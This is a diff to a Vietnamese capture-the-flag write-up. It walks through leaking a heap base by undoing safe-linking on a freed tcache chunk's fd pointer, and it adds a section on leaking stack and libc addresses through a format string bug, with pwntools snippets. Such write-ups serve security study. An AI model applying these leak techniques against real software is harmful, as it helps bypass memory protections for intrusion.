@@ -718,7 +718,7 @@ p.sendlineafter(b'>',b'0')
 
 Quan sát chunk ta vừa free thì thấy giá trị nằm đầu tiên đó chính là fd pointer.
 
-Nhưng vì là chunk duy nhất trong danh sách liên kết nên fd pointer này được mã hóa:
+Vì là chunk duy nhất trong danh sách liên kết nên fd pointer này được mã hóa:
 
 ```py
 fd = NULL ^ ( pos >> 12 )
@@ -728,22 +728,30 @@ fd = NULL ^ ( pos >> 12 )
 
 <img width="842" height="485" alt="image" src="https://github.com/user-attachments/assets/ed34c73d-92bf-41da-aef3-0f8421e000b1" />
 
-Giá trị fd có cấu trúc giống hệt heap base, chỉ có 3 bits cuối bị thiếu do đã bị dịch phải 12 bit.
+Giá trị fd có cấu trúc giống hệt heap base, chỉ có 3 bits cuối bị thiếu do đã bị dịch phải 12 bits.
 
 Nếu như leak giá trị này ra và dịch trái 12 bit thì ta sẽ có được địa chỉ heap base.
 
+Sử dụng hàm `edit_pet` để in giá trị nằm ở fd pointer:
 
 ```py
 p.sendlineafter(b'>',b'3')    #in ra fd pointer
 p.sendlineafter(b'>',b'0')
 p.recvuntil(b'name: ')
 heap_leak=u64(p.recv(5)+b'\x00'*3)
-heap_leak=heap_leak<<12      #dịch trái 12 bít
+heap_leak=heap_leak<<12      #dịch trái 12 bits
 log.info('heap leak: '+hex(heap_leak))
 ```
 
 <img width="722" height="281" alt="image" src="https://github.com/user-attachments/assets/1c83546c-1843-45c1-8f2b-aadb1a9eef0a" />
 
+# Leak Stack & Libc
+
+Trong cùng hàm `edit_pet` mà nãy ta dùng thì có lỗ hổng format string. Bây giờ vào stack xem có gì khai thác.
+
+<img width="937" height="351" alt="image" src="https://github.com/user-attachments/assets/402c779e-4a8c-4087-bc3e-895b8d3132f5" />
+
+Trong stack có địa chỉ stack và libc để leak và ta đã tính được vị trí của chúng để đưa vào format. Sử dụng %8$p và %13$p để in giá trị tại 
 
 # RESULT
 
